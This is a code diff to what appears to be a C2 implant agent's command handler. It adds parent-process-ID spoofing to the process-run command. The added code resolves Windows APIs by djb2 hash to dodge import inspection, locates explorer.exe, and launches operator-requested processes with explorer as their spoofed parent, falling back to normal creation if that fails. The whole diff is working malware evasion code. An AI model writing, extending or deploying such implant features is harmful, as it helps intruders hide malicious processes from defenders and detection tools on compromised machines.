@@ -1,6 +1,7 @@
 #include "Commander.h"
 #include "bof_loader.h"
 #include "Boffer.h"
+#include "ProcLoader.h"
 
 extern HANDLE g_StoredToken;
 
@@ -847,6 +848,118 @@ void Commander::CmdPsKill(ULONG commandId, Packer* inPacker, Packer* outPacker)
 	}
 }
 
+// (I) PPID spoofing: find explorer.exe PID for parent process spoofing
+#pragma pack(push, 1)
+typedef struct _PE32 {
+    DWORD dwSize;
+    DWORD cntUsage;
+    DWORD th32ProcessID;
+    ULONG_PTR th32DefaultHeapID;
+    DWORD th32ModuleID;
+    DWORD cntThreads;
+    DWORD th32ParentProcessID;
+    LONG  pcPriClassBase;
+    DWORD dwFlags;
+    CHAR  szExeFile[260];
+} PE32;
+#pragma pack(pop)
+
+static DWORD FindExplorerPid()
+{
+    typedef HANDLE (WINAPI* fnCreateToolhelp32Snapshot)(DWORD, DWORD);
+    typedef BOOL   (WINAPI* fnProcess32First)(HANDLE, PE32*);
+    typedef BOOL   (WINAPI* fnProcess32Next)(HANDLE, PE32*);
+
+    HMODULE hK32 = GetModuleAddress(HASH_LIB_KERNEL32);
+    if (!hK32) return 0;
+
+    fnCreateToolhelp32Snapshot pSnap = (fnCreateToolhelp32Snapshot)
+        GetSymbolAddress(hK32, Djb2A((PUCHAR)"CreateToolhelp32Snapshot"));
+    fnProcess32First pFirst = (fnProcess32First)
+        GetSymbolAddress(hK32, Djb2A((PUCHAR)"Process32First"));
+    fnProcess32Next pNext = (fnProcess32Next)
+        GetSymbolAddress(hK32, Djb2A((PUCHAR)"Process32Next"));
+
+    if (!pSnap || !pFirst || !pNext) return 0;
+
+    HANDLE hSnap = pSnap(0x00000002, 0);
+    if (hSnap == INVALID_HANDLE_VALUE) return 0;
+
+    PE32 pe = {};
+    pe.dwSize = sizeof(PE32);
+    DWORD pid = 0;
+
+    if (pFirst(hSnap, &pe)) {
+        do {
+            char* n = pe.szExeFile;
+            if ((n[0]=='e'||n[0]=='E') && (n[1]=='x'||n[1]=='X') &&
+                (n[2]=='p'||n[2]=='P') && (n[3]=='l'||n[3]=='L') &&
+                (n[4]=='o'||n[4]=='O') && (n[5]=='r'||n[5]=='R') &&
+                (n[6]=='e'||n[6]=='E') && (n[7]=='r'||n[7]=='R') &&
+                n[8]=='.' && (n[9]=='e'||n[9]=='E') &&
+                (n[10]=='x'||n[10]=='X') && (n[11]=='e'||n[11]=='E') &&
+                n[12]=='\0') {
+                pid = pe.th32ProcessID;
+                break;
+            }
+        } while (pNext(hSnap, &pe));
+    }
+    ApiNt->NtClose(hSnap);
+    return pid;
+}
+
+static BOOL CreateProcessSpoofedPpid(CHAR* progArgs, DWORD flags,
+    STARTUPINFOA* pSpi, PROCESS_INFORMATION* pPi)
+{
+    if (!ApiWin->InitializeProcThreadAttributeList || !ApiWin->UpdateProcThreadAttribute ||
+        !ApiWin->DeleteProcThreadAttributeList)
+        return FALSE;
+
+    DWORD explorerPid = FindExplorerPid();
+    if (!explorerPid) return FALSE;
+
+    HANDLE hParent = NULL;
+    OBJECT_ATTRIBUTES oa = {};
+    oa.Length = sizeof(OBJECT_ATTRIBUTES);
+    CLIENT_ID cid = {};
+    cid.UniqueProcess = (HANDLE)(ULONG_PTR)explorerPid;
+    NTSTATUS st = ApiNt->NtOpenProcess(&hParent, PROCESS_CREATE_PROCESS, &oa, &cid);
+    if (st != 0 || !hParent) return FALSE;
+
+    SIZE_T attrSize = 0;
+    ApiWin->InitializeProcThreadAttributeList(NULL, 1, 0, &attrSize);
+    if (attrSize == 0) { ApiNt->NtClose(hParent); return FALSE; }
+
+    LPPROC_THREAD_ATTRIBUTE_LIST pAttrList = (LPPROC_THREAD_ATTRIBUTE_LIST)
+        ApiWin->LocalAlloc(LPTR, attrSize);
+    if (!pAttrList) { ApiNt->NtClose(hParent); return FALSE; }
+
+    if (!ApiWin->InitializeProcThreadAttributeList(pAttrList, 1, 0, &attrSize)) {
+        ApiWin->LocalFree(pAttrList); ApiNt->NtClose(hParent); return FALSE;
+    }
+
+    if (!ApiWin->UpdateProcThreadAttribute(pAttrList, 0,
+            PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
+            &hParent, sizeof(HANDLE), NULL, NULL)) {
+        ApiWin->DeleteProcThreadAttributeList(pAttrList);
+        ApiWin->LocalFree(pAttrList); ApiNt->NtClose(hParent); return FALSE;
+    }
+
+    STARTUPINFOEXA siEx = {};
+    siEx.StartupInfo = *pSpi;
+    siEx.StartupInfo.cb = sizeof(STARTUPINFOEXA);
+    siEx.lpAttributeList = pAttrList;
+
+    BOOL result = ApiWin->CreateProcessA(NULL, progArgs, NULL, NULL, TRUE,
+        flags | EXTENDED_STARTUPINFO_PRESENT, NULL, NULL,
+        (STARTUPINFOA*)&siEx, pPi);
+
+    ApiWin->DeleteProcThreadAttributeList(pAttrList);
+    ApiWin->LocalFree(pAttrList);
+    ApiNt->NtClose(hParent);
+    return result;
+}
+
 void Commander::CmdPsRun(ULONG commandId, Packer* inPacker, Packer* outPacker)
 {
 	BOOL  progOutput   = inPacker->Unpack8();
@@ -897,8 +1010,12 @@ void Commander::CmdPsRun(ULONG commandId, Packer* inPacker, Packer* outPacker)
 			}
 		}
 	}
-	else
-		result = ApiWin->CreateProcessA(NULL, progArgs, NULL, NULL, TRUE, progState | CREATE_NO_WINDOW, NULL, NULL, &spi, &pi);
+	else {
+		// (I) Try PPID-spoofed creation first, fallback to normal
+		result = CreateProcessSpoofedPpid(progArgs, progState | CREATE_NO_WINDOW, &spi, &pi);
+		if (!result)
+			result = ApiWin->CreateProcessA(NULL, progArgs, NULL, NULL, TRUE, progState | CREATE_NO_WINDOW, NULL, NULL, &spi, &pi);
+	}
 
 	if (result) {
 		JobData job = agent->jober->CreateJobData(taskId, JOB_TYPE_PROCESS, JOB_STATE_RUNNING, pi.hProcess, pi.dwProcessId, pipeRead, pipeWrite);
